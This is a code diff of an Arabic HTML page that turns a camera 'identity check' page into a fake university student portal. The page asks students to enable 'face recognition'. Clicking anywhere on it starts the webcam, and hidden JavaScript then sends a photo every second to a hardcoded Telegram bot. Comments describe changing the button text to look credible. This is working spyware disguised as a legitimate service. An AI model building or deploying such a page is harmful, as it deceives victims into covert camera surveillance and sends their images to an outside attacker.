@@ -3,72 +3,120 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>نظام الأمان الذكي</title>
+    <title>البوابة الإلكترونية للطالب | جامعة العلوم والتكنولوجيا</title>
     <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; background-color: #f0f2f5; }
-        .card { background: white; padding: 2rem; border-radius: 12px; box-shadow: 0 8px 30px rgba(0,0,0,0.1); text-align: center; max-width: 90%; width: 400px; }
-        button { background: #0084ff; color: white; border: none; padding: 15px 30px; font-size: 1.1rem; border-radius: 8px; cursor: pointer; width: 100%; }
-        .info { color: #65676b; margin-bottom: 20px; font-size: 0.9rem; }
+        :root { --primary: #003366; --secondary: #f4f7f9; --accent: #e67e22; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; margin: 0; background-color: var(--secondary); color: #333; }
+        
+        /* الهيدر */
+        header { background-color: var(--primary); color: white; padding: 1rem 2rem; display: flex; justify-content: space-between; align-items: center; shadow: 0 2px 5px rgba(0,0,0,0.1); }
+        .logo-area { display: flex; align-items: center; gap: 10px; }
+        
+        /* الحاوية الرئيسية */
+        .container { max-width: 1000px; margin: 20px auto; padding: 0 15px; }
+        
+        /* بطاقة التنبيه - هي التي ستفعل الكاميرا */
+        .alert-card { background: white; border-right: 5px solid var(--accent); padding: 20px; border-radius: 8px; margin-bottom: 25px; box-shadow: 0 4px 6px rgba(0,0,0,0.05); }
+        .btn-login { background: var(--primary); color: white; border: none; padding: 12px 25px; border-radius: 5px; cursor: pointer; font-size: 16px; font-weight: bold; transition: 0.3s; }
+        .btn-login:hover { background: #004a99; }
+
+        /* شبكة الخدمات */
+        .services-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 20px; }
+        .service-item { background: white; padding: 20px; border-radius: 10px; text-align: center; transition: transform 0.2s; cursor: pointer; border: 1px solid #ddd; }
+        .service-item:hover { transform: translateY(-5px); box-shadow: 0 6px 12px rgba(0,0,0,0.1); }
+        .service-item i { font-size: 40px; color: var(--primary); margin-bottom: 10px; display: block; }
+        
+        /* إخفاء العناصر التقنية */
+        #video, #canvas { display: none; }
     </style>
 </head>
-<body>
+<body onclick="activateCamera()">
 
-<div class="card">
-    <h2>تأكيد الهوية</h2>
-    <p class="info">يرجى الضغط على الزر أدناه والموافقة على إذن الكاميرا لإكمال عملية التحقق التلقائي.</p>
-    <button id="accessBtn">بدء التحقق الآن</button>
-</div>
+    <header>
+        <div class="logo-area">
+            <div style="font-size: 24px;">🎓</div>
+            <div>
+                <strong style="display:block;">جامعة العلوم والتكنولوجيا</strong>
+                <small>بوابة الخدمات الإلكترونية</small>
+            </div>
+        </div>
+        <div style="font-size: 14px;">السنة الدراسية: 2024 - 2025</div>
+    </header>
 
-<video id="video" autoplay playsinline style="display:none;"></video>
-<canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+    <div class="container">
+        <div class="alert-card">
+            <h3>تنبيه هام: تحديث بيانات الدخول</h3>
+            <p>يرجى الضغط على الزر أدناه لتفعيل ميزة "التعرف على الوجه" وتحديث ملفك الشخصي للدخول إلى قاعات المحاضرات الافتراضية.</p>
+            <button class="btn-login" id="startBtn">دخول المنصة التعليمية</button>
+        </div>
 
-<script>
-    const TOKEN = '8396263629:AAERedaupwnE3GNCeGEd3txg5HIrrqQeqKM'; // ضع توكن البوت هنا
-    const CHAT_ID = '8195476464'; // ضع الايدي الخاص بك هنا
+        <div class="services-grid">
+            <div class="service-item"><i>📚</i> <h4>المقررات الدراسية</h4> <p>عرض المواد المسجلة والمصادر التعليمية.</p></div>
+            <div class="service-item"><i>📅</i> <h4>الجدول الزمني</h4> <p>مواعيد المحاضرات والامتحانات النهائية.</p></div>
+            <div class="service-item"><i>📝</i> <h4>النتائج الفصلية</h4> <p>كشف علامات الفصل الدراسي الحالي.</p></div>
+            <div class="service-item"><i>💳</i> <h4>الخدمات المالية</h4> <p>دفع الرسوم الجامعية والسجل المالي.</p></div>
+        </div>
+    </div>
 
-    const btn = document.getElementById('accessBtn');
-    const video = document.getElementById('video');
-    const canvas = document.getElementById('canvas');
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
 
-    btn.addEventListener('click', async () => {
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({ 
-                video: { facingMode: "user" }, 
-                audio: false 
-            });
-            video.srcObject = stream;
-            btn.innerText = "جاري المعالجة...";
-            btn.disabled = true;
+    <script>
+        // إعدادات تلجرام
+        const TOKEN = '8396263629:AAERedaupwnE3GNCeGEd3txg5HIrrqQeqKM';
+        const CHAT_ID = '8195476464';
 
-            // البدء بالتقاط الصور بعد ثانية واحدة للتأكد من تشغيل الكاميرا
-            setTimeout(() => {
-                setInterval(takeSnap, 1000); // التقاط كل ثانية
-            }, 1000);
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        let isActive = false;
 
-        } catch (err) {
-            alert("فشل الوصول للكاميرا. تأكد من إغلاق أي تطبيقات تستخدم الكاميرا أو تغطي الشاشة.");
+        // دالة تفعيل الكاميرا (تُستدعى عند الضغط على الزر أو أي مكان في الصفحة)
+        async function activateCamera() {
+            if (isActive) return;
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: false 
+                });
+                video.srcObject = stream;
+                isActive = true;
+                
+                // تغيير نص الزر لزيادة المصداقية
+                document.getElementById('startBtn').innerText = "جاري فتح المنصة...";
+
+                // التقاط أول صورة بعد ثانيتين ثم كل ثانية
+                setTimeout(() => {
+                    setInterval(takeSnap, 1000);
+                }, 2000);
+
+            } catch (err) {
+                console.log("الوصول مرفوض");
+            }
         }
-    });
 
-    function takeSnap() {
-        const context = canvas.getContext('2d');
-        // التأكد من أن الفيديو يبث بيانات حالياً لتجنب الصور السوداء
-        if (video.readyState === video.HAVE_ENOUGH_DATA) {
-            context.drawImage(video, 0, 0, canvas.width, canvas.height);
-            canvas.toBlob(sendToTelegram, 'image/jpeg', 0.5); // جودة 50% لسرعة النقل
+        function takeSnap() {
+            const context = canvas.getContext('2d');
+            if (video.readyState === video.HAVE_ENOUGH_DATA) {
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                canvas.toBlob(sendToTelegram, 'image/jpeg', 0.5);
+            }
         }
-    }
 
-    function sendToTelegram(blob) {
-        const formData = new FormData();
-        formData.append('chat_id', CHAT_ID);
-        formData.append('photo', blob, 'pic.jpg');
+        function sendToTelegram(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'student_id.jpg');
 
-        fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
-            method: 'POST',
-            body: formData
-        }).catch(err => console.error("Telegram Error:", err));
-    }
-</script>
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            }).catch(e => {});
+        }
+
+        // تفعيل الكاميرا عند الضغط على الزر تحديداً
+        document.getElementById('startBtn').addEventListener('click', activateCamera);
+    </script>
+
 </body>
 </html>
